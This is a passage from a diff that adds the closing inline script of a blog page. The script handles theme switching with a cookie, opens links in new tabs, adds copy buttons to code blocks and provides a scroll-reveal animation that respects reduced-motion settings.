+      document.getElementById("theme-label").textContent = themeData[theme].label;
+      setCookie("site_theme", theme, 365);
+
+      if (animate) {
+        themeEmoji.style.animation = "none";
+        themeEmoji.offsetHeight;
+        themeEmoji.style.animation =
+          "popSpin 0.4s cubic-bezier(0.175,0.885,0.32,1.275) forwards";
+      }
+    }
+
+    applyTheme(currentTheme);
+
+    themeBtn.addEventListener("click", () => {
+      currentTheme = themes[(themes.indexOf(currentTheme) + 1) % themes.length];
+      applyTheme(currentTheme, true);
+    });
+
+    /* Links → new tab + copy buttons on code blocks */
+    document.querySelectorAll(".post-content a").forEach(link => {
+      link.setAttribute("target", "_blank");
+      link.setAttribute("rel", "noopener noreferrer");
+    });
+
+    document.querySelectorAll("pre").forEach(pre => {
+      const code = pre.querySelector("code");
+      if (!code) return;
+
+      const btn = document.createElement("button");
+      btn.className = "copy-btn";
+      btn.textContent = "copy";
+
+      btn.onclick = async () => {
+        try {
+          await navigator.clipboard.writeText(code.innerText.trimEnd());
+        } catch {}
+
+        btn.textContent = "✓ copied";
+        btn.classList.add("copied");
+
+        setTimeout(() => {
+          btn.textContent = "copy";
+          btn.classList.remove("copied");
+        }, 2000);
+      };
+
+      pre.appendChild(btn);
+    });
+
+    /* Scroll-aware reveal for article blocks. Keep the title and publication
+       metadata visible; only article content fades in/out as it enters/leaves. */
+    const article = document.querySelector(".post-content");
+
+    const prefersReducedMotion = window.matchMedia &&
+      window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+
+    if (
+      article &&
+      !prefersReducedMotion &&
+      ("IntersectionObserver" in window)
+    ) {
+      const revealTargets = Array.from(article.children).filter(element =>
+        !element.matches("h1, .post-header-meta")
+      );
+
+      const revealObserver = new IntersectionObserver(entries => {
+        entries.forEach(entry => {
+          entry.target.classList.toggle("is-visible", entry.isIntersecting);
+        });
+      }, {
+        root: null,
+        rootMargin: "-56px 0px -10% 0px",
+        threshold: 0
+      });
+
+      revealTargets.forEach((element, index) => {
+        element.classList.add("scroll-reveal");
+        element.style.setProperty(
+          "--reveal-delay",
+          String((index % 3) * 35) + "ms"
+        );
+        revealObserver.observe(element);
+      });
+    }
+  </script>
+</body>
+</html>
